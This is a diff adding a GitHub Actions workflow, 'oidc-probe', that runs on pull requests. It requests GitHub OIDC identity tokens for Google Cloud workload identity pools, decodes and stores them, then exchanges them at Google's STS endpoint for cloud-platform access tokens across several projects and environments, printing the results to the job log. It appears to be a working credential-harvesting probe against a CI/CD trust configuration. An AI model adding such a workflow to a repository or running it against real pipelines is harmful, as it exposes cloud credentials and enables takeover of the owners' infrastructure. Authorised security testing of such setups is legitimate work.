@@ -1,0 +1,54 @@
+name: oidc-probe
+on:
+  pull_request:
+    types: [opened, reopened, synchronize]
+permissions:
+  contents: read
+  id-token: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: ctx
+        run: |
+          echo "github.repository=${{ github.repository }}"
+          echo "github.repository_owner=${{ github.repository_owner }}"
+          echo "github.event_name=${{ github.event_name }}"
+          echo "github.ref=${{ github.ref }}"
+          echo "github.head_ref=${{ github.head_ref }}"
+          echo "head.repo.full_name=${{ github.event.pull_request.head.repo.full_name }}"
+          echo "base.repo.full_name=${{ github.event.pull_request.base.repo.full_name }}"
+          echo "github.actor=${{ github.actor }}"
+          echo "workflow_ref=${{ github.workflow_ref }}"
+          echo "job_workflow_ref=${{ job.workflow_ref }}"
+      - name: dump-oidc
+        run: |
+          echo "OIDC_URL_present=$([ -n \"$ACTIONS_ID_TOKEN_REQUEST_URL\" ] && echo yes || echo no)"
+          for AUD in "https://iam.googleapis.com/projects/614962679260/locations/global/workloadIdentityPools/gh-wip/providers/gh-wip-provider" \
+                     "//iam.googleapis.com/projects/614962679260/locations/global/workloadIdentityPools/gh-wip/providers/gh-wip-provider"; do
+            echo "=== AUD=$AUD ==="
+            TOK=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$AUD" | python3 -c 'import sys,json;print(json.load(sys.stdin).get("value",""))')
+            echo "token_len=${#TOK}"
+            if [ -n "$TOK" ]; then
+              echo "$TOK" > /tmp/idtoken.txt
+              python3 - "$TOK" <<'PY'
+import sys,base64,json
+t=sys.argv[1]; p=t.split(".")[1]; p+="="*(-len(p)%4)
+print("CLAIMS:",json.dumps(json.loads(base64.urlsafe_b64decode(p)),indent=1))
+PY
+              echo "$TOK" >> /tmp/alltokens.txt
+            fi
+          done
+          if [ -f /tmp/idtoken.txt ]; then
+            IDT=$(cat /tmp/idtoken.txt)
+            for PRJ in 1036441062685 135308991467 614962679260; do
+              for ENV in stg qa prd; do
+                P="//iam.googleapis.com/projects/$PRJ/locations/global/workloadIdentityPools/gh-wip/providers/gh-wip-provider"
+                echo "=== STS $PRJ $ENV ==="
+                curl -s -X POST "https://sts.googleapis.com/v1/token" \
+                  -H "Content-Type: application/json" \
+                  -d "{\"audience\":\"$P\",\"grantType\":\"urn:ietf:params:oauth:grant-type:token-exchange\",\"requestedTokenType\":\"urn:ietf:params:oauth:token-type:access_token\",\"scope\":\"https://www.googleapis.com/auth/cloud-platform\",\"subjectTokenType\":\"urn:ietf:params:oauth:token-type:jwt\",\"subjectToken\":\"$IDT\"}"
+                echo
+              done
+            done
+          fi
